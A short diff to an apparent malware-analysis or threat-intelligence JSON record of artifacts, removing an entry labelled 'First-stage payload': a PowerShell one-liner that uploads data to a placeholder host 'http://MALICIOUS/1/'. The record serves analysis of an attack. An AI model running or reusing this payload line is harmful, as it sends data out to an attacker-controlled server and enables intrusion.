@@ -11,12 +11,6 @@
  "queries": [],
  "artifacts": [
   {
-   "kind": "script",
-   "platform": "windows",
-   "raw": "WindowsPowerShell\\v10\\powershell (New-Object NetWebClient)UploadString(\"http://MALICIOUS/1/\",\"tHSb\")|$env:E -",
-   "section": "First-stage payload"
-  },
-  {
    "kind": "command",
    "platform": "windows",
    "raw": "powershell -File \"$scriptPath\"",
